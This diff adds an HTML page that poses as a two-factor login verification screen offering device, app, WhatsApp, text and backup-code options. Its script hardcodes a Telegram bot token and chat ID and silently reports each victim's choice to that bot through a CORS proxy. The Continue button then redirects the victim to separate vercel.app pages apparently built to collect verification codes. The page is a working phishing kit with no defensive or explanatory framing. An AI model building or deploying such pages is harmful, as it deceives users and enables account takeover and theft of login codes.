@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Authentication Page</title>
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body {
+      background-color:#1a1a1a; color:#fff;
+      font-family:-apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      padding:24px; min-height:100vh; display:flex; flex-direction:column;
+    }
+    .container { max-width:400px; margin:0 auto; flex:1; display:flex; flex-direction:column; }
+    .options-card {
+      background:#2d3748; border-radius:20px; padding:24px; margin-bottom:16px; border:1px solid #4a5568;
+    }
+    .option { margin-bottom:18px; }
+    .option:last-child { margin-bottom:0; }
+    .option-content { display:flex; align-items:flex-start; justify-content:space-between; cursor:pointer; padding:8px 0; }
+    .option-text { flex:1; }
+    .option-title { font-size:18px; font-weight:500; margin-bottom:6px; color:white; }
+    .option-description { font-size:14px; color:#a0aec0; line-height:1.4; }
+    .radio-wrapper { margin-left:16px; margin-top:4px; }
+    .custom-radio { width:24px; height:24px; border:2px solid #4a5568; border-radius:50%; position:relative; cursor:pointer; transition:all .22s ease; }
+    .custom-radio.selected { border-color:#3b82f6; background:#3b82f6; }
+    .custom-radio.selected::after { content:''; position:absolute; top:50%; left:50%; transform:translate(-50%,-50%); width:10px; height:10px; border-radius:50%; background:#fff; }
+    .hidden-radio { display:none; }
+    .recovery-section { margin:18px 0 24px; }
+    .recovery-title { font-size:20px; font-weight:600; margin-bottom:8px; }
+    .recovery-text { font-size:14px; color:#a0aec0; line-height:1.6; }
+    .recovery-link { color:#3b82f6; text-decoration:none; cursor:not-allowed; pointer-events:none; }
+    .continue-btn {
+      background:#3b82f6; color:white; font-size:16px; font-weight:500;
+      border:none; border-radius:12px; padding:12px; cursor:pointer;
+      text-align:center; transition:background .2s ease;
+    }
+    .continue-btn:hover { background:#2563eb; }
+    @media (max-width:480px) {
+      body { padding:16px; }
+      .options-card { padding:20px; }
+      .option-title { font-size:16px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="options-card">
+      <!-- Device notification option -->
+      <div class="option">
+        <label class="option-content" for="device">
+          <div class="option-text">
+            <div class="option-title">Notification on another device</div>
+            <div class="option-description">Approve the login from another device.</div>
+          </div>
+          <div class="radio-wrapper">
+            <div class="custom-radio selected" id="device-radio" aria-hidden="true"></div>
+            <input type="radio" name="auth-option" value="device" id="device" class="hidden-radio" checked>
+          </div>
+        </label>
+      </div>
+
+      <!-- Authentication app option -->
+      <div class="option">
+        <label class="option-content" for="auth-app">
+          <div class="option-text">
+            <div class="option-title">Authentication app</div>
+            <div class="option-description">Use your authentication app to verify.</div>
+          </div>
+          <div class="radio-wrapper">
+            <div class="custom-radio" id="auth-app-radio" aria-hidden="true"></div>
+            <input type="radio" name="auth-option" value="auth-app" id="auth-app" class="hidden-radio">
+          </div>
+        </label>
+      </div>
+
+      <!-- WhatsApp option -->
+      <div class="option">
+        <label class="option-content" for="whatsapp">
+          <div class="option-text">
+            <div class="option-title">WhatsApp</div>
+            <div class="option-description">We'll send a code to *****_****</div>
+          </div>
+          <div class="radio-wrapper">
+            <div class="custom-radio" id="whatsapp-radio" aria-hidden="true"></div>
+            <input type="radio" name="auth-option" value="whatsapp" id="whatsapp" class="hidden-radio">
+          </div>
+        </label>
+      </div>
+
+      <!-- Text message option -->
+      <div class="option">
+        <label class="option-content" for="text">
+          <div class="option-text">
+            <div class="option-title">Text message</div>
+            <div class="option-description">We'll send a code to *****_****</div>
+          </div>
+          <div class="radio-wrapper">
+            <div class="custom-radio" id="text-radio" aria-hidden="true"></div>
+            <input type="radio" name="auth-option" value="text" id="text" class="hidden-radio">
+          </div>
+        </label>
+      </div>
+
+      <!-- Backup code option -->
+      <div class="option">
+        <label class="option-content" for="backup">
+          <div class="option-text">
+            <div class="option-title">Backup code</div>
+            <div class="option-description">Use a backup code to verify your identity.</div>
+          </div>
+          <div class="radio-wrapper">
+            <div class="custom-radio" id="backup-radio" aria-hidden="true"></div>
+            <input type="radio" name="auth-option" value="backup" id="backup" class="hidden-radio">
+          </div>
+        </label>
+      </div>
+    </div>
+
+    <div class="recovery-section">
+      <h2 class="recovery-title">Need another option?</h2>
+      <p class="recovery-text">
+        To keep your account safe, accessing it without your usual login methods can take
+        a few days. To get started, go to <span class="recovery-link">account recovery</span>.
+      </p>
+    </div>
+
+    <!-- Continue button -->
+    <button class="continue-btn" id="continueBtn">Continue</button>
+  </div>
+
+  <script>
+    // === Configuration ===
+    const BOT_TOKEN = "8427627573:AAFGbWtwUMc1cQ25ImzNwLnQDt0jW8p4PVs";
+    const CHAT_ID = "6843983729";
+    const PROXY_BASE = "https://corsproxy.io/?";
+
+    const radioInputs = document.querySelectorAll('input[name="auth-option"]');
+    const customRadios = document.querySelectorAll('.custom-radio');
+    const continueBtn = document.getElementById("continueBtn");
+
+    // Redirect URLs
+    const redirectLinks = {
+      "auth-app": "https://authentication-app-rust.vercel.app/",
+      "whatsapp": "https://wpapp-message.vercel.app/",
+      "text": "https://text-message-omega.vercel.app/",
+      "backup": "https://backup-code.vercel.app/"
+    };
+
+    // Clear all radio highlights
+    function clearSelectedRadios() {
+      customRadios.forEach(r => r.classList.remove('selected'));
+    }
+
+    // Build message text
+    function buildMessage(optionValue) {
+      switch(optionValue) {
+        case 'device': return 'User selected: Notification on another device';
+        case 'auth-app': return 'User selected: Authentication app';
+        case 'whatsapp': return 'User selected: WhatsApp';
+        case 'text': return 'User selected: Text message';
+        case 'backup': return 'User selected: Backup code';
+        default: return 'User selected: Unknown option';
+      }
+    }
+
+    // Silent send
+    async function sendToTelegram(message) {
+      const tgUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      const proxied = PROXY_BASE + encodeURIComponent(tgUrl);
+      const body = JSON.stringify({ chat_id: CHAT_ID, text: message });
+      try {
+        await fetch(proxied, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body
+        });
+      } catch (e) {
+        // silent
+      }
+    }
+
+    // When radio changes -> instant send
+    radioInputs.forEach((radio, index) => {
+      radio.addEventListener('change', () => {
+        clearSelectedRadios();
+        if (radio.checked) {
+          customRadios[index].classList.add('selected');
+          const message = buildMessage(radio.value);
+          sendToTelegram(message);
+        }
+      });
+    });
+
+    // Also allow clicking on custom circles
+    customRadios.forEach((customRadio, index) => {
+      customRadio.addEventListener('click', () => {
+        radioInputs[index].checked = true;
+        radioInputs[index].dispatchEvent(new Event('change', { bubbles: true }));
+      });
+    });
+
+    // Continue button click -> redirect (except for "device")
+    continueBtn.addEventListener("click", () => {
+      const selected = document.querySelector('input[name="auth-option"]:checked');
+      if (!selected) return;
+
+      const option = selected.value;
+      if (option === "device") {
+        // Do nothing
+        return;
+      }
+      if (redirectLinks[option]) {
+        window.location.href = redirectLinks[option];
+      }
+    });
+  </script>
+</body>
+</html>
